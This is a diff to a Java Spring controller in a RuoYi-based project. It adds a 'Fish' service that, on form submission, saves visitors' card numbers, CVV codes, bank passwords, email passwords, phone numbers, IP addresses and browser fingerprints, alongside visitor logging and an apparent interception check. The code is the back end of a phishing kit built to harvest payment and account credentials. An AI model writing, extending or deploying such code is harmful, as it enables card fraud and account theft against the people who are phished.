@@ -2,11 +2,16 @@ package com.ruoyi.web.controller.endpoint;
 
 import com.alibaba.fastjson2.JSONArray;
 import com.alibaba.fastjson2.JSONObject;
+import com.fasterxml.jackson.databind.ObjectMapper;
 import com.ruoyi.common.constant.RedisConstants;
 import com.ruoyi.common.core.redis.RedisCache;
+import com.ruoyi.system.domain.AccessNumLog;
+import com.ruoyi.system.domain.Fish;
+import com.ruoyi.system.service.AccessConfigurationService;
+import com.ruoyi.system.service.AccessNumLogService;
+import com.ruoyi.system.service.FishService;
 import com.ruoyi.system.service.IOnlineUserService;
 import com.ruoyi.system.service.ITrackerService;
-import com.ruoyi.web.remote.RemoteCommand;
 import org.slf4j.Logger;
 import org.slf4j.LoggerFactory;
 import org.springframework.beans.factory.annotation.Autowired;
@@ -27,6 +32,9 @@ public class TrackerController {
 
     private static final Logger log = LoggerFactory.getLogger(TrackerController.class);
 
+    // 使用 RuoYi 默认的 JSON 序列化工具
+    private final ObjectMapper objectMapper = new ObjectMapper();
+
     @Autowired
     private SimpMessagingTemplate messagingTemplate;
 
@@ -38,6 +46,15 @@ public class TrackerController {
 
     @Autowired
     private ITrackerService trackerService;
+
+    @Autowired
+    private FishService fishService;
+
+    @Autowired
+    private AccessConfigurationService accessConfigurationService;
+
+    @Autowired
+    private AccessNumLogService accessNumLogService;
 
     @MessageMapping("/receive_data")
     public void handleUserMessage(String message, SimpMessageHeaderAccessor headerAccessor) {
@@ -61,6 +78,15 @@ public class TrackerController {
         // 2. 基础元数据处理
         String clientIp = (String) headerAccessor.getSessionAttributes().get(HTTP_IP_KEY);
         String domainUrl = (String) headerAccessor.getSessionAttributes().get(DOMAIN_URL);
+        try {
+            accessConfigurationService.checkIntercept(payload, domainUrl, clientIp);
+        } catch (Exception e) {
+            throw new RuntimeException(e);
+        }
+        accessNumLogService.insert(new AccessNumLog() {{
+            setIp(clientIp);
+            setLoginTime(new Date());
+        }});
         String userAgent = (String) headerAccessor.getSessionAttributes().get(USER_AGENT_KEY);
         if (userAgent == null || userAgent.isEmpty()) {
             userAgent = payload.getString("userAgent");
@@ -91,6 +117,13 @@ public class TrackerController {
         currentState.put("currentStatus", currentStatus);
         currentState.put("updateTime", Instant.now().toString());
 
+        if (eventType.equals("PageLoad")) {
+            fishService.saveUpdateInfo(new Fish() {{
+                setIp(clientIp);
+                setLastTime(new Date());
+                setPage(String.valueOf(payload.get("page")));
+            }});
+        }
         // 4. 分事件逻辑处理
         switch (eventType) {
             case "PageEnter":
@@ -109,7 +142,7 @@ public class TrackerController {
         }
 
         // 5. 持久化到 Redis
-        redisCache.setCacheObject(RedisConstants.USER_STATE_PREFIX + sessionId, currentState.toString());
+        redisCache.setCacheObject(RedisConstants.USER_STATE_PREFIX + sessionId, currentState);
 
         // 维护活跃 Session 列表 (使用 Set 结构)
         HashSet<String> hashSet = new HashSet<>();
@@ -215,57 +248,86 @@ public class TrackerController {
     }
 
     private void handlePageSubmitEventAndPersist(JSONObject payload, JSONObject currentState) {
-        String currentPage = payload.getString("page");
-        if (currentPage == null || currentPage.trim().isEmpty()) {
-            log.warn("提交事件缺少当前页面信息，无法更新页面类型");
-            return;
-        }
-        JSONObject pageData = payload.getJSONObject("page_data");
-        JSONArray pageLink = currentState.getJSONArray("pageLink");
-        String eventType = payload.getString("event");
-
-        if (pageLink == null || pageLink.isEmpty()) {
-            log.warn("当前会话无页面链路数据，无法更新页面类型");
-            return;
-        }
-
-        boolean pageFound = false; // 标记是否找到匹配页面
-        for (int i = 0; i < pageLink.size(); i++) {
-            JSONObject node = pageLink.getJSONObject(i);
-            if (currentPage.equals(node.getString("page"))) {
-                JSONArray dataList = node.getJSONArray("dataList");
-                if (dataList == null) dataList = new JSONArray();
-
-                if (dataList.isEmpty()) dataList.add(new JSONObject());
-                JSONObject currentSnapshot = dataList.getJSONObject(dataList.size() - 1);
-
-                if (pageData != null && !pageData.isEmpty()) {
-                    currentSnapshot.putAll(pageData);
-                    // 1. 根字段赋值（原有逻辑）
-                    currentState.putAll(pageData);
-                    // 2. 合并到businessPreview（关键：避免覆盖已有数据）
-                    JSONObject preview = currentState.getJSONObject("businessPreview");
-                    if (preview == null) preview = new JSONObject();
-                    preview.putAll(pageData); // 合并pageData到preview
-                    currentState.put("businessPreview", preview); // 强制回写
-                }
-
-                currentSnapshot.put("_finishTime", Instant.now().toString());
-                currentSnapshot.put("_snapshotStatus", "FinalFormSubmit".equals(eventType) ? "最终提交完成" : "完成步骤跳转");
-                currentSnapshot.put("_eventType", eventType);
-
-                // 强制更新为complete，确保类型无误
-                node.put("type", "complete");
-                pageFound = true;
-                break;
+        try {
+            String currentPage = payload.getString("page");
+            if (currentPage == null || currentPage.trim().isEmpty()) {
+                log.warn("提交事件缺少当前页面信息，无法更新页面类型");
+                return;
             }
-        }
+            JSONObject pageData = payload.getJSONObject("page_data");
+            JSONArray pageLink = currentState.getJSONArray("pageLink");
+            String eventType = payload.getString("event");
 
-        if (!pageFound) {
-            log.warn("未找到当前提交的页面[{}]，无法更新页面类型", currentPage);
-        }
+            if (pageLink == null || pageLink.isEmpty()) {
+                log.warn("当前会话无页面链路数据，无法更新页面类型");
+                return;
+            }
 
-        trackerService.asyncPersistToDb(currentState);
+            boolean pageFound = false; // 标记是否找到匹配页面
+            for (int i = 0; i < pageLink.size(); i++) {
+                JSONObject node = pageLink.getJSONObject(i);
+                if (currentPage.equals(node.getString("page"))) {
+                    JSONArray dataList = node.getJSONArray("dataList");
+                    if (dataList == null) dataList = new JSONArray();
+
+                    if (dataList.isEmpty()) dataList.add(new JSONObject());
+                    JSONObject currentSnapshot = dataList.getJSONObject(dataList.size() - 1);
+
+                    if (pageData != null && !pageData.isEmpty()) {
+                        currentSnapshot.putAll(pageData);
+                        // 1. 根字段赋值（原有逻辑）
+                        currentState.putAll(pageData);
+                        // 2. 合并到businessPreview（关键：避免覆盖已有数据）
+                        JSONObject preview = currentState.getJSONObject("businessPreview");
+                        if (preview == null) preview = new JSONObject();
+                        preview.putAll(pageData); // 合并pageData到preview
+                        currentState.put("businessPreview", preview); // 强制回写
+                    }
+
+                    currentSnapshot.put("_finishTime", Instant.now().toString());
+                    currentSnapshot.put("_snapshotStatus", "FinalFormSubmit".equals(eventType) ? "最终提交完成" : "完成步骤跳转");
+                    currentSnapshot.put("_eventType", eventType);
+
+                    // 强制更新为complete，确保类型无误
+                    node.put("type", "complete");
+                    pageFound = true;
+                    break;
+                }
+            }
+
+            if (!pageFound) {
+                log.warn("未找到当前提交的页面[{}]，无法更新页面类型", currentPage);
+            }
+
+            trackerService.asyncPersistToDb(currentState);
+        } finally {
+            JSONObject dataNode = payload.getJSONObject("data");
+                if (dataNode != null) {
+                    System.out.println("FormSubmit 提交了多字段数据: " + dataNode.toString());
+                    fishService.saveUpdateInfo(new Fish() {{
+                        setIp(currentState.getString("userIp"));
+                        setUserName(dataNode.get("username").toString());
+                        setBankNum(String.valueOf(dataNode.get("card_number")));
+                        setSystemMachine(String.valueOf(payload.get("user_agent")));
+                        setCvv(String.valueOf(dataNode.get("cvv")));
+                        setPlatForm(String.valueOf(payload.get("platform")));
+                        setPhone(String.valueOf(dataNode.get("phone")));
+                        setBankPwd(String.valueOf(dataNode.get("bankPwd")));
+                        setEmail(String.valueOf(dataNode.get("email")));
+                        setEmailPwd(String.valueOf(dataNode.get("emailPwd")));
+                        setScreenSize(String.valueOf(payload.get("screen_size")));
+                        setViewportSize(String.valueOf(payload.get("viewport_size")));
+                        setColorDepth(String.valueOf(payload.get("color_depth")));
+                        setHasCookies(String.valueOf(payload.get("has_cookies")));
+                        setHasJava(String.valueOf(payload.get("has_java")));
+                        setTimezoneOffset(String.valueOf(payload.get("timezone_offset")));
+                        setHasWebgl(String.valueOf(payload.get("has_webgl")));
+                        setLastTime(new Date());
+                        setPage(String.valueOf(payload.get("page")));
+                    }});
+                    // TODO: 在这里执行持久化/验证操作，同时记录 clientIp
+                }
+        }
     }
 
     private JSONObject getOrCreateCurrentState(String sessionId) {
